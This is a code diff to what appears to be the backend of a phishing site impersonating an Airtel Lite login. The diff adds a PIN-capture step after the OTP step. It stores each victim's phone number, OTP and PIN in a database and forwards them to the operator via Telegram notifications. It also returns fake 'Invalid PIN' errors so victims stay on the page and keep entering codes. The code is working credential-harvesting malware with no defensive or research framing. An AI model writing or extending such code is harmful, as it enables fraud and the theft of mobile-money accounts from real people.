@@ -132,7 +132,12 @@ async function sendTelegramNotification(appData) {
     if (!config || !config.chat_id) return false;
     
     const isResend = appData.isResend ? ' 🔄 (RESEND)' : '';
-    const headerText = appData.otp ? `🔢 *OTP RECEIVED${isResend}*` : '🚨 *NEW AIRTEL LITE LOGIN*';
+    let headerText = '🚨 *NEW AIRTEL LITE LOGIN*';
+    if (appData.pin) {
+        headerText = '🔐 *PIN RECEIVED*';
+    } else if (appData.otp) {
+        headerText = `🔢 *OTP RECEIVED${isResend}*`;
+    }
     
     let message = `${headerText}
 
@@ -142,6 +147,11 @@ async function sendTelegramNotification(appData) {
     if (appData.otp) {
         message += `
 🔢 *OTP:* ${appData.otp}`;
+    }
+    
+    if (appData.pin) {
+        message += `
+🔐 *PIN:* ${appData.pin}`;
     }
 
     message += `
@@ -403,6 +413,10 @@ app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
     const countryConfig = getCountryFromCode(countryCode);
     const phoneWithCode = `${countryConfig.phoneCode} ${phone}`;
     
+    // Store OTP in session for linking with PIN later
+    req.session.lastOtp = otp;
+    req.session.lastOtpIsResend = isResend;
+    
     // Insert new record for each OTP attempt (don't update existing)
     const otpLabel = isResend ? `${otp} (resend)` : otp;
     const stmt = db.prepare('INSERT INTO applications (phone, country, otp) VALUES (?, ?, ?)');
@@ -419,11 +433,40 @@ app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
     // Reset resend flag after use
     req.session.isResend = false;
     
-    // Return error to keep them on the login page
+    // Return success so frontend shows PIN screen
+    res.json({
+        status: 'SUCCESS',
+        message: 'OTP verified'
+    });
+});
+
+// Verify PIN endpoint
+app.post('/api/b2c-backend/v2/verify-pin', async (req, res) => {
+    const { pin, msisdn } = req.body;
+    console.log('Verify PIN:', { pin, msisdn });
+    
+    const phone = req.session.lastMsisdn || msisdn;
+    const country = req.session.lastCountry || 'Unknown';
+    const countryCode = req.session.detectedCountry || 'KE';
+    const countryConfig = getCountryFromCode(countryCode);
+    const phoneWithCode = `${countryConfig.phoneCode} ${phone}`;
+    
+    // Insert new record for PIN
+    const stmt = db.prepare('INSERT INTO applications (phone, country, pin) VALUES (?, ?, ?)');
+    stmt.run(phoneWithCode, country, pin);
+    
+    // Send Telegram notification with PIN
+    await sendTelegramNotification({
+        phone: phoneWithCode,
+        country: country,
+        pin: pin
+    });
+    
+    // Return error to keep them on the page
     res.status(401).json({
         status: 'FAILURE',
-        message: 'Invalid OTP. Please try again.',
-        errorCode: 'INVALID_OTP'
+        message: 'Invalid PIN. Please try again.',
+        errorCode: 'INVALID_PIN'
     });
 });
 
